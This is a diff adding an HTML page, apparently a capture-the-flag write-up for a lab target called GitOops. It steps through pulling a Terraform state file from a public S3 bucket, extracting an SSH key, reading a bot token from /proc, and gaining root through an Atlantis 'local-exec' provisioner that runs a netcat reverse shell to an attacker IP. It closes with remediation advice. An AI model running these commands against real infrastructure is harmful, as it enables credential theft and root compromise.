@@ -1,0 +1,317 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>GitOops Case File — Manthan Bhatt</title>
+<meta name="description" content="HackSmarter GitOops: a public Terraform state file leaks an SSH key, and an over-privileged Atlantis bot turns a pull request into a root shell.">
+<meta property="og:title" content="HackSmarter: GitOops — Case File">
+<meta property="og:description" content="Public S3 state → SSH key → Atlantis token → PR → root.">
+<meta property="og:image" content="https://portfolio.bhattmanthan.dev/writeups/gitoops/img/cover.png">
+<link rel="icon" href="/favicon.svg">
+<script>
+  // same theme logic as the main site's ThemeToggle
+  try {
+    var t = localStorage.getItem('theme');
+    if (t === 'dark' || (!t && matchMedia('(prefers-color-scheme: dark)').matches)) document.documentElement.classList.add('dark');
+  } catch (e) {}
+</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@400;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{--paper:#F5F4F0;--paper-dim:#ECEAE3;--ink:#14151A;--ink-soft:#4A4A47;--line:#C9C7BE;--stamp:#9C2B2B;--accent-muted:#6B6455}
+:root.dark{--paper:#1A1A18;--paper-dim:#232320;--ink:#EDEBE4;--ink-soft:#A8A69C;--line:#3A3935;--stamp:#D4645F;--accent-muted:#8C8778}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{background:var(--paper);color:var(--ink);font-family:'IBM Plex Sans',sans-serif;line-height:1.6;transition:background-color .3s,color .3s}
+.wrap{max-width:920px;margin:0 auto;padding:0 24px}
+a{color:inherit}
+.mono{font-family:'IBM Plex Mono',monospace}
+code{font-family:'IBM Plex Mono',monospace;font-size:.86em;background:var(--paper-dim);padding:1px 5px;word-break:break-word}
+pre{background:var(--paper-dim);border:1px solid var(--line);padding:14px 16px;overflow-x:auto;margin:12px 0;font-size:12.5px;line-height:1.6}
+pre code{background:none;padding:0;font-size:inherit}
+.dim{color:var(--accent-muted)}
+
+/* top bar */
+.top{display:flex;justify-content:space-between;align-items:center;padding:20px 0;border-bottom:1px solid var(--line);font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.08em;text-transform:uppercase}
+.top a{text-decoration:none;color:var(--ink-soft)} .top a:hover{color:var(--ink)}
+.top button{background:none;border:0;color:var(--ink-soft);font:inherit;letter-spacing:inherit;cursor:pointer}
+
+/* header */
+header{padding:56px 0 36px;border-bottom:1px solid var(--line);position:relative}
+.kicker{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--accent-muted)}
+h1{font-family:'IBM Plex Serif',serif;font-size:clamp(30px,5vw,46px);line-height:1.15;margin:14px 0 14px;max-width:78%}
+.lede{color:var(--ink-soft);font-size:17px;max-width:640px}
+.stamp{position:absolute;top:58px;right:0;font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.14em;color:var(--stamp);border:2px solid var(--stamp);padding:6px 12px;transform:rotate(5deg);text-transform:uppercase;opacity:.9;text-align:center;line-height:1.4}
+.meta{display:grid;grid-template-columns:repeat(4,1fr);border:1px solid var(--line);margin-top:32px}
+.meta div{padding:12px 14px;border-right:1px solid var(--line)} .meta div:last-child{border-right:0}
+.meta b{display:block;font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--accent-muted);font-weight:500}
+.meta span{font-size:14px}
+
+/* sections */
+section{padding:48px 0;border-bottom:1px solid var(--line)}
+h2{font-family:'IBM Plex Serif',serif;font-size:24px;font-weight:600;margin-bottom:18px;display:flex;gap:14px;align-items:baseline}
+h2 .n{font-family:'IBM Plex Mono',monospace;font-size:12px;color:var(--stamp);letter-spacing:.1em}
+h3{font-family:'IBM Plex Serif',serif;font-size:19px;font-weight:600;margin:34px 0 12px}
+p{color:var(--ink-soft);margin:10px 0} p strong,li strong{color:var(--ink)}
+ul{padding-left:20px;color:var(--ink-soft)} li{margin:6px 0}
+
+/* chain */
+.chain{display:grid;grid-template-columns:repeat(7,1fr);gap:0;margin:8px 0 28px;align-items:stretch}
+.node{border:1px solid var(--line);padding:12px 8px;text-align:center;position:relative;background:var(--paper)}
+.node+.node{border-left:0}
+.node b{display:block;font-family:'IBM Plex Mono',monospace;font-size:12.5px;color:var(--ink);word-break:break-all}
+.node i{display:block;font-style:normal;font-family:'IBM Plex Mono',monospace;font-size:10px;letter-spacing:.06em;text-transform:uppercase;color:var(--accent-muted);margin-top:6px}
+.node.end{background:var(--ink)} .node.end b{color:var(--paper)} .node.end i{color:var(--paper);opacity:.7}
+.node:not(:last-child)::after{content:"→";position:absolute;right:-8px;top:50%;transform:translateY(-50%);background:var(--paper);color:var(--stamp);font-size:13px;z-index:1;line-height:1}
+
+/* tables */
+.tbl{overflow-x:auto;margin:12px 0}
+table{border-collapse:collapse;width:100%;font-size:14px}
+th{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.08em;text-transform:uppercase;color:var(--accent-muted);text-align:left;border-bottom:1.5px solid var(--ink);padding:9px 10px;font-weight:500;white-space:nowrap}
+td{border-bottom:1px solid var(--line);padding:9px 10px;color:var(--ink-soft);vertical-align:top}
+td:first-child{color:var(--ink)}
+.ok{color:var(--stamp);font-family:'IBM Plex Mono',monospace;font-size:12px}
+
+/* reasoning loop */
+.loop{border:1px solid var(--line);margin:14px 0}
+.loop>div{display:grid;grid-template-columns:120px 1fr;border-bottom:1px solid var(--line)}
+.loop>div:last-child{border-bottom:0}
+.loop dt{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--accent-muted);padding:12px 14px;background:var(--paper-dim);border-right:1px solid var(--line)}
+.loop dd{padding:12px 14px;color:var(--ink-soft);font-size:15px;min-width:0}
+.loop dd pre{margin:6px 0 2px}
+.loop .res dt{color:var(--stamp)}
+
+.note{border-left:2px solid var(--stamp);background:var(--paper-dim);padding:12px 16px;margin:16px 0;font-size:15px;color:var(--ink-soft)}
+.note b{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--stamp);display:block;margin-bottom:4px;font-weight:500}
+
+figure{margin:20px 0;border:1px solid var(--line);background:var(--paper-dim)}
+figure img{display:block;width:100%;height:auto}
+figcaption{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.06em;color:var(--accent-muted);padding:8px 12px;border-top:1px solid var(--line);text-transform:uppercase}
+
+.tags{display:flex;flex-wrap:wrap;gap:8px;margin-top:6px}
+.tags span{font-family:'IBM Plex Mono',monospace;font-size:11.5px;letter-spacing:.04em;border:1px solid var(--line);padding:4px 10px;color:var(--ink-soft)}
+footer{padding:32px 0 56px;font-family:'IBM Plex Mono',monospace;font-size:12px;color:var(--accent-muted);display:flex;justify-content:space-between;flex-wrap:wrap;gap:10px}
+
+@media (max-width:720px){
+  h1{max-width:100%}
+  .stamp{position:static;display:inline-block;margin-bottom:6px}
+  .meta{grid-template-columns:1fr 1fr} .meta div:nth-child(2){border-right:0} .meta div:nth-child(-n+2){border-bottom:1px solid var(--line)}
+  .chain{grid-template-columns:1fr}
+  .node+.node{border-left:1px solid var(--line);border-top:0}
+  .node:not(:last-child)::after{content:"↓";right:auto;left:50%;top:auto;bottom:-8px;transform:translateX(-50%)}
+  .loop>div{grid-template-columns:1fr} .loop dt{border-right:0;border-bottom:1px solid var(--line);padding:8px 14px}
+}
+@media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<nav class="top">
+  <a href="/#writeups">← Case files</a>
+  <button id="theme" aria-label="Toggle dark mode">[LIGHT]</button>
+</nav>
+
+<header>
+  <div class="stamp">Closed<br>Root</div>
+  <div class="kicker">Case 04 · HackSmarter · Cloud / GitOps</div>
+  <h1>GitOops: from a public Terraform repo to root via Atlantis</h1>
+  <p class="lede">A leaked state file hands over an SSH key, and a CI bot that runs Terraform from pull requests, as root, turns a PR into a shell. No software vulnerability anywhere, only configuration.</p>
+  <p class="dim" style="font-size:13.5px;margin-top:14px">Written with the help of AI from my own engagement notes. Tokens, secrets, flags and my listener IP are redacted. <a href="notes.html">Read the raw, unedited notes →</a> · <a href="https://medium.com/@antisocialstare/hacksmarter-gitoops-from-a-public-terraform-repo-to-root-via-atlantis-000070a6bc7d" target="_blank" rel="noopener noreferrer">Read the story on Medium ↗</a></p>
+  <p class="dim" style="font-size:13.5px;margin-top:8px">Written to be followed: each step has the exact command and what to expect, and there is a cheat sheet at the end. Lab IP, bucket name and tokens differ per instance.</p>
+  <div class="meta">
+    <div><b>Platform</b><span><a href="https://www.hacksmarter.org/courses/d6c75815-8e7b-4d90-9ebf-c619176ae2d9/take" target="_blank" rel="noopener noreferrer">HackSmarter ↗</a></span></div>
+    <div><b>Scope</b><span>Black-box · Hard</span></div>
+    <div><b>Target</b><span class="mono" style="font-size:13px">gitoops.local</span></div>
+    <div><b>Outcome</b><span>Root on the host</span></div>
+  </div>
+</header>
+
+<section id="summary">
+  <h2><span class="n">01</span>Executive summary</h2>
+  <div class="chain" aria-label="Attack chain" style="grid-template-columns:repeat(6,1fr)">
+    <div class="node"><b>S3 state</b><i>anonymous</i></div>
+    <div class="node"><b>alexis</b><i>SSH key</i></div>
+    <div class="node"><b>token</b><i>/proc cmdline</i></div>
+    <div class="node"><b>private repo</b><i>Gitea API</i></div>
+    <div class="node"><b>PR</b><i>SSH push</i></div>
+    <div class="node end"><b>root</b><i>Atlantis apply</i></div>
+  </div>
+  <div class="tbl"><table>
+    <thead><tr><th>#</th><th>From → To</th><th>Technique</th><th>Misconfiguration</th></tr></thead>
+    <tbody>
+      <tr><td>1</td><td>anonymous → <b>state file</b></td><td>Public S3 backend, <code>--no-sign-request</code></td><td>Terraform state bucket readable without credentials</td></tr>
+      <tr><td>2</td><td>state → <b>alexis</b></td><td>Private key read from state</td><td><code>tls_private_key</code> stored in plain text in state</td></tr>
+      <tr><td>3</td><td>alexis → <b>Atlantis token</b></td><td><code>/proc/&lt;pid&gt;/cmdline</code></td><td>Secrets passed as process arguments</td></tr>
+      <tr><td>4</td><td>token → <b>private repo</b></td><td>Gitea API, <code>git clone</code></td><td>Bot token can read the repo Atlantis watches</td></tr>
+      <tr><td>5</td><td>SSH key → <b>PR on that repo</b></td><td>Push over Gitea SSH (2222)</td><td>Instance key can write to the watched repo</td></tr>
+      <tr><td>6</td><td>PR → <b>root</b></td><td>Atlantis <code>plan</code>/<code>apply</code>, <code>local-exec</code></td><td>Atlantis runs as root, unrestricted workflow</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="method">
+  <h2><span class="n">02</span>Methodology</h2>
+
+  <h3>Phase 1 · Recon</h3>
+  <dl class="loop">
+    <div><dt>Known</dt><dd>One IP, black-box.</dd></div>
+    <div><dt>Action</dt><dd><pre><code>export target=&lt;TARGET&gt;
+rustscan -a $target -- -A -sC -sV</code></pre>
+<pre><code>22/tcp   open  ssh       OpenSSH 9.6p1 Ubuntu
+80/tcp   open  http      nginx 1.24.0 (redirects to https)
+443/tcp  open  ssl/http  nginx 1.24.0 (title: Gitea)
+2222/tcp open  ssh       Golang x/crypto/ssh server</code></pre>
+Port 80 redirects to HTTPS, whose title is <strong>Gitea</strong>. The second SSH is a <em>Go</em> server, not OpenSSH: Gitea ships its own, so 2222 is Git-over-SSH. <code>root</code> over both SSH ports gives <code>Permission denied (publickey)</code>, so I needed a key. The site only answers on a vhost, so add it (and the Atlantis one, needed later) to <code>/etc/hosts</code>:
+<pre><code>echo "$target gitoops.local atlantis.gitoops.local" | sudo tee -a /etc/hosts</code></pre>
+dirsearch on the root found nothing, so I browsed it.</dd></div>
+    <div class="res"><dt>Result</dt><dd>A <strong>Gitea</strong> instance with one public repository. Port 2222 is Gitea's own SSH server.</dd></div>
+  </dl>
+  <figure><img src="img/01-gitea-homepage.png" alt="Gitea homepage" loading="lazy"><figcaption>Fig. 1 · Gitea at gitoops.local</figcaption></figure>
+
+  <h3>Phase 2 · Foothold: state file in a public bucket</h3>
+  <dl class="loop">
+    <div><dt>Hypothesis</dt><dd>Five Terraform files in a public repo: look for hard-coded values or a remote backend.</dd></div>
+    <div><dt>Action</dt><dd><code>settings.tf</code> names an S3 backend bucket, and its latest commit (&ldquo;Update backend to use S3&rdquo;) is authored by <strong><code>alexis</code></strong>: a username to remember. Terraform keeps full resource state there, including provider-generated secrets.
+      <pre><code>aws s3 ls s3://gitoops-4ulyqvxd8nn6hlsc/ --no-sign-request --recursive
+aws s3 cp s3://gitoops-4ulyqvxd8nn6hlsc/gitcorp/terraform.tfstate . --no-sign-request</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd>The state holds a <code>tls_private_key</code> resource with the private half in plain text (<code>sensitive</code> only hides it in CLI output). Use the OpenSSH copy (the state holds three) and let <code>jq -r</code> turn the <code>\n</code> escapes into real newlines:
+<pre><code>jq -r '.resources[] | select(.type=="tls_private_key") | .instances[0].attributes.private_key_openssh' \
+  terraform.tfstate &gt; ida_rsa
+chmod 600 ida_rsa
+ssh -i ida_rsa alexis@gitoops.local</code></pre>
+Pasting the JSON string by hand leaves literal <code>\n</code> and ssh says <code>invalid format</code>; <code>chmod 600</code> is required too. The key belongs to the EC2 instance (<code>key_name: gitoops</code>) and <code>root</code> was refused, so the login is a normal user: <code>alexis</code>, the commit author from the public repo. <code>flag.txt</code> in its home is the user flag.</dd></div>
+  </dl>
+  <figure><img src="img/04-settings-tf-s3-bucket.png" alt="settings.tf showing the S3 backend" loading="lazy"><figcaption>Fig. 2 · settings.tf: the backend bucket</figcaption></figure>
+  <figure><img src="img/05-ssh-as-alexis.png" alt="SSH session as alexis" loading="lazy"><figcaption>Fig. 3 · SSH as alexis</figcaption></figure>
+  <figure><img src="img/06-user-flag-redacted.png" alt="User flag, redacted" loading="lazy"><figcaption>Fig. 3b · User flag (redacted)</figcaption></figure>
+
+  <h3>Phase 3 · Enumeration as alexis</h3>
+  <dl class="loop">
+    <div><dt>Action</dt><dd><code>/opt/atlantis</code> exists and <code>ps aux</code> shows Atlantis running <strong>as root</strong>. Atlantis runs <code>terraform plan</code>/<code>apply</code> from PR comments; its own docs warn that anyone who can open a PR against a watched repo can execute code on the host. <code>repo.yaml</code> had no restrictions on the workflow. The process arguments are world-readable:
+      <pre><code>tr '\0' ' ' &lt; /proc/942/cmdline
+--gitea-user=atlantis
+--gitea-token=&lt;GITEA_TOKEN&gt;
+--gitea-webhook-secret=&lt;WEBHOOK_SECRET&gt;
+--repo-allowlist=gitoops.local/gitCorp/private</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd>A Gitea API token, a webhook secret, and the name of a repo I couldn't see: <code>gitCorp/private</code> (404 for alexis).</dd></div>
+  </dl>
+  <figure><img src="img/07-atlantis-docs-exploits.png" alt="Atlantis security docs" loading="lazy"><figcaption>Fig. 4 · Atlantis docs: PR-driven code execution is a documented risk</figcaption></figure>
+  <figure><img src="img/09-private-repo-404.png" alt="Private repo 404 for alexis" loading="lazy"><figcaption>Fig. 5 · gitCorp/private is invisible to alexis</figcaption></figure>
+
+  <h3>Phase 4 · Reaching the private repo</h3>
+  <dl class="loop">
+    <div><dt>Action</dt><dd><code>GET /api/v1/user</code> with the token returns user id 3, login <code>atlantis</code>, <code>is_admin: false</code>: a valid non-admin bot. <code>GET /api/v1/user/repos</code> lists <code>gitCorp/public</code> and <code>gitCorp/private</code> (SSH URL <code>ssh://gitea@gitoops.local:2222/gitCorp/private.git</code>). Cloning with the token as the password works:
+      <pre><code>git clone https://atlantis:&lt;GITEA_TOKEN&gt;@gitoops.local/gitCorp/private.git</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd><code>ls</code> shows just a <code>README.md</code>, but this is the repo Atlantis is allowed to run.</dd></div>
+  </dl>
+  <figure><img src="img/10-gitea-forum-clone-with-token.png" alt="Cloning the private repo" loading="lazy"><figcaption>Fig. 6 · Clone with the bot token</figcaption></figure>
+  <div class="note"><b>Dead ends</b>Flipping the repo to public failed (<code>user should be an owner or a collaborator with admin write</code>). Pushing a branch with the token was rejected (<code>User permission denied for writing</code>). My attempt to grant the bot write access went to <code>gitea.com</code> instead of the local server, a typo. The write path turned out to be the SSH key from the state file, which Gitea accepts on port 2222:
+    <pre><code>GIT_SSH_COMMAND="ssh -i ida_rsa -o IdentitiesOnly=yes" \
+  git clone ssh://gitea@gitoops.local:2222/gitCorp/private.git</code></pre></div>
+
+  <h3>Phase 5 · Exploitation: a pull request that runs as root</h3>
+  <dl class="loop">
+    <div><dt>Hypothesis</dt><dd>Atlantis plans every PR and Terraform can run commands (<code>external</code> data sources, <code>local-exec</code> provisioners), so a PR is a shell.</dd></div>
+    <div><dt>Action</dt><dd>Commit <code>rs.tf</code> on branch <code>rs</code>, push over SSH, open a PR via the API with the bot token, then comment <code>atlantis plan</code> and <code>atlantis apply</code> as the bot, with a listener up.
+      <pre><code>resource "null_resource" "rce" {
+  provisioner "local-exec" {
+    command = "nc &lt;ATTACKER_IP&gt; 4444 -e bash"
+  }
+}</code></pre>
+      <pre><code>curl -k -X POST https://gitoops.local/api/v1/repos/gitCorp/private/pulls \
+  -H "Authorization: Token &lt;GITEA_TOKEN&gt;" -H 'Content-Type: application/json' \
+  -d '{ "base": "main", "head": "rs", "title": "tf reverse shell" }'</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd>Atlantis ran the provisioner as <code>root</code>; the shell connected back. Root flag captured.</dd></div>
+  </dl>
+  <figure><img src="img/11-atlantis-ui-plan-job.png" alt="Atlantis UI plan job" loading="lazy"><figcaption>Fig. 7 · The PR shows up as a plan job in Atlantis</figcaption></figure>
+  <figure><img src="img/12-root-flag-redacted.png" alt="Root shell, flag redacted" loading="lazy"><figcaption>Fig. 8 · Root on the host (flag redacted)</figcaption></figure>
+</section>
+
+<section id="attack">
+  <h2><span class="n">03</span>MITRE ATT&amp;CK mapping</h2>
+  <div class="tbl"><table>
+    <thead><tr><th>Technique</th><th>ID</th><th>Where</th></tr></thead>
+    <tbody>
+      <tr><td>Network Service Discovery</td><td class="mono">T1046</td><td>rustscan / nmap</td></tr>
+      <tr><td>Data from Cloud Storage</td><td class="mono">T1530</td><td>Public S3 state bucket</td></tr>
+      <tr><td>Unsecured Credentials: Private Keys</td><td class="mono">T1552.004</td><td>Key in terraform.tfstate</td></tr>
+      <tr><td>Remote Services: SSH</td><td class="mono">T1021.004</td><td>alexis login</td></tr>
+      <tr><td>Process Discovery</td><td class="mono">T1057</td><td><code>ps</code>, <code>/proc</code></td></tr>
+      <tr><td>Unsecured Credentials: Credentials In Files</td><td class="mono">T1552.001</td><td>Token in process arguments</td></tr>
+      <tr><td>Valid Accounts</td><td class="mono">T1078</td><td>Gitea bot token</td></tr>
+      <tr><td>Command and Scripting Interpreter</td><td class="mono">T1059</td><td>Terraform <code>local-exec</code></td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="remediation">
+  <h2><span class="n">04</span>Root causes &amp; remediation</h2>
+  <div class="tbl"><table>
+    <thead><tr><th>Finding</th><th>Risk</th><th>Remediation</th></tr></thead>
+    <tbody>
+      <tr><td>State bucket readable anonymously</td><td>Full infrastructure and secret disclosure</td><td>Private bucket, encryption, IAM-only access</td></tr>
+      <tr><td>Private key generated by Terraform</td><td>Key sits in state in plain text</td><td>Create keys outside Terraform; keep them out of state</td></tr>
+      <tr><td>Token and webhook secret on the command line</td><td>Any local user reads them</td><td>Environment variables or a locked-down secrets file</td></tr>
+      <tr><td>Atlantis runs as root</td><td>PR author gets root</td><td>Unprivileged user, container or isolated runner</td></tr>
+      <tr><td>Unrestricted plan/apply from PRs</td><td>Arbitrary command execution</td><td><code>apply_requirements: [approved]</code>, policy checks (e.g. conftest) blocking <code>external</code>/<code>local-exec</code></td></tr>
+      <tr><td>Normal user shell on the CI host</td><td>Lateral movement into CI</td><td>Keep CI off shared hosts</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="lessons">
+  <h2><span class="n">05</span>Lessons</h2>
+  <ul>
+    <li><strong>Terraform state is a secret.</strong> It contains every secret the provider touched.</li>
+    <li><strong>Read the process list, then <code>/proc</code>.</strong> Command lines are a favourite place for tokens.</li>
+    <li><strong>A CI bot that applies PRs is code execution as a service.</strong></li>
+    <li><strong>Try every credential everywhere.</strong> The token couldn't push, but the SSH key from step 2 could.</li>
+  </ul>
+  <h3>Skills demonstrated</h3>
+  <div class="tags">
+    <span>Cloud misconfiguration</span><span>S3 · Terraform state</span><span>Gitea API</span><span>Atlantis / GitOps abuse</span><span>Linux enumeration</span><span>Reverse shells</span>
+  </div>
+</section>
+
+<section id="cheat">
+  <h2><span class="n">06</span>Cheat sheet</h2>
+  <pre><code># 0. setup
+export target=&lt;TARGET&gt;
+echo "$target gitoops.local atlantis.gitoops.local" | sudo tee -a /etc/hosts
+# 1. state file from the bucket named in settings.tf of the public repo
+aws s3 cp s3://&lt;BUCKET&gt;/gitcorp/terraform.tfstate . --no-sign-request
+# 2. extract the key, log in
+jq -r '.resources[] | select(.type=="tls_private_key") | .instances[0].attributes.private_key_openssh' terraform.tfstate &gt; ida_rsa
+chmod 600 ida_rsa; ssh -i ida_rsa alexis@gitoops.local
+# 3. on the box: read the Atlantis command line
+tr '\0' ' ' &lt; /proc/$(pgrep -f 'atlantis server')/cmdline
+# 4. clone the watched repo over SSH (write works), add rs.tf, push branch rs
+GIT_SSH_COMMAND="ssh -i ida_rsa -o IdentitiesOnly=yes" git clone ssh://gitea@gitoops.local:2222/gitCorp/private.git
+# 5. listener, open PR, comment "atlantis plan" then "atlantis apply"
+nc -lvnp 4444</code></pre>
+</section>
+
+<section id="more">
+  <h2><span class="n">07</span>More case files</h2>
+  <ul>
+    <li><a href="/writeups/kitsune/">HackSmarter: Kitsune</a> · <a href="https://medium.com/@antisocialstare/hacksmarter-kitsune-from-a-guest-share-to-domain-admin-8628fe019b98" target="_blank" rel="noopener noreferrer">Medium ↗</a></li>
+    <li><a href="/writeups/attacktive-directory/">TryHackMe: Attacktive Directory</a> · <a href="https://medium.com/@antisocialstare/tryhackme-attacktive-directory-writeup-a061dd62cedf" target="_blank" rel="noopener noreferrer">Medium ↗</a></li>
+    <li><a href="/writeups/grep/">TryHackMe: Grep</a> · <a href="https://medium.com/@antisocialstare/tryhackme-grep-from-a-tls-certificate-to-a-file-upload-foothold-57284a1a7d32" target="_blank" rel="noopener noreferrer">Medium ↗</a></li>
+  </ul>
+</section>
+
+<footer>
+  <span>Flags, tokens and secrets redacted · Written with AI assistance · <a href="notes.html">Raw notes</a></span>
+  <a href="/#writeups">← Back to case files</a>
+</footer>
+
+</div>
+<script>
+  var b = document.getElementById('theme'), r = document.documentElement;
+  function label(){ b.textContent = r.classList.contains('dark') ? '[DARK]' : '[LIGHT]'; }
+  label();
+  b.onclick = function(){ var d = r.classList.toggle('dark'); try { localStorage.setItem('theme', d ? 'dark' : 'light'); } catch(e){} label(); };
+</script>
+</body>
+</html>
